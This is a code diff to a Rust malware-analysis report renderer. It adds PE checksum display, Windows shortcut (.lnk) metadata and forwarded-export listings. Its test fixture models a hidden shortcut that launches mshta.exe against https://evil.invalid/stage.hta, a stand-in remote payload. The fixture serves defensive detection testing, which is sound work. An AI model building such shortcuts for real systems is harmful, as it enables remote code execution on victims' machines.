@@ -237,6 +237,16 @@ pub fn render_html_report(report: &AnalysisReport, events: &[TelemetryEvent]) ->
             if pe.is_dotnet {
                 base.push_str(" · <strong>Runtime:</strong> .NET CLR");
             }
+            if let Some(claimed) = pe.claimed_checksum {
+                let sum_text = match pe.computed_checksum {
+                    Some(calc) if calc == claimed => format!("0x{claimed:08x} (OK)"),
+                    Some(calc) => format!(
+                        "<span style='color:var(--warn)'>0x{claimed:08x} != 0x{calc:08x}</span>"
+                    ),
+                    None => format!("0x{claimed:08x}"),
+                };
+                base.push_str(&format!(" · <strong>CheckSum:</strong> {sum_text}"));
+            }
             if !pe.packer_sections.is_empty()
                 || !pe.truncated_sections.is_empty()
                 || pe.overlay_payload_type.is_some()
@@ -294,7 +304,23 @@ pub fn render_html_report(report: &AnalysisReport, events: &[TelemetryEvent]) ->
             }
             base
         }
-        Some(pe) => format!("Non-PE | Entropy: {:.2}", pe.file_entropy),
+        Some(pe) => {
+            if let Some(lnk) = &report.static_lnk {
+                format!(
+                    "Windows Kısayol (.lnk) | Hedef: <code>{}</code> | Argümanlar: <code>{}</code> | Pencere: <code>{}</code>",
+                    escape_html(
+                        lnk.target_path
+                            .as_deref()
+                            .or(lnk.relative_path.as_deref())
+                            .unwrap_or("-")
+                    ),
+                    escape_html(lnk.arguments.as_deref().unwrap_or("-")),
+                    escape_html(lnk.show_command.as_deref().unwrap_or("-"))
+                )
+            } else {
+                format!("Non-PE | Entropy: {:.2}", pe.file_entropy)
+            }
+        }
         None => "N/A".to_string(),
     };
 
@@ -367,6 +393,18 @@ pub fn render_html_report(report: &AnalysisReport, events: &[TelemetryEvent]) ->
                 pe.exports.len(),
                 preview.join(", "),
                 extra
+            ));
+        }
+        if !pe.forwarded_exports.is_empty() {
+            let fwd_items: String = pe
+                .forwarded_exports
+                .iter()
+                .take(32)
+                .map(|f| format!("<li><code>{}</code></li>", escape_html(f)))
+                .collect();
+            iat_section.push_str(&format!(
+                "<h2>PE Export Forwarder'lar ({})</h2><div class='card'><ul>{fwd_items}</ul></div>",
+                pe.forwarded_exports.len()
             ));
         }
     }
@@ -792,5 +830,54 @@ mod tests {
         assert!(html.contains("id=\"kdx-sarif\""));
         assert!(html.contains("SARIF 2.1"));
         assert!(html.contains("Process Injection &amp; Native API"));
+
+        let mut rep_lnk = rep.clone();
+        rep_lnk.static_pe = Some(crate::PeMetadata {
+            is_pe: false,
+            arch: "non-pe".to_string(),
+            is_dll: false,
+            subsystem: "unknown".to_string(),
+            file_entropy: 3.1,
+            high_entropy_packed_hint: false,
+            sections: Vec::new(),
+            compile_timestamp: None,
+            pdb_path: None,
+            imports: Vec::new(),
+            delay_imports: Vec::new(),
+            import_hash: None,
+            export_dll_name: None,
+            exports: Vec::new(),
+            has_authenticode: false,
+            authenticode_signer: None,
+            overlay_bytes: 0,
+            overlay_entropy: 0.0,
+            rich_hash: None,
+            rich_entries: Vec::new(),
+            has_tls_callbacks: false,
+            packer_sections: Vec::new(),
+            timestomp_hint: None,
+            version_info: None,
+            is_dotnet: false,
+            mitigations: crate::PeSecurityMitigations::default(),
+            ep_section: None,
+            ep_outside_code_section: false,
+            rwx_sections: Vec::new(),
+            overlay_payload_type: None,
+            truncated_sections: Vec::new(),
+            masquerade_hint: None,
+            forwarded_exports: Vec::new(),
+            claimed_checksum: None,
+            computed_checksum: None,
+        });
+        rep_lnk.static_lnk = Some(crate::LnkMetadata {
+            is_lnk: true,
+            target_path: Some(r"C:\Windows\System32\mshta.exe".to_string()),
+            arguments: Some("https://evil.invalid/stage.hta".to_string()),
+            show_command: Some("Hidden (SW_HIDE)".to_string()),
+            ..Default::default()
+        });
+        let html_lnk = render_html_report(&rep_lnk, &events);
+        assert!(html_lnk.contains("Windows Kısayol (.lnk)"));
+        assert!(html_lnk.contains("mshta.exe"));
     }
 }
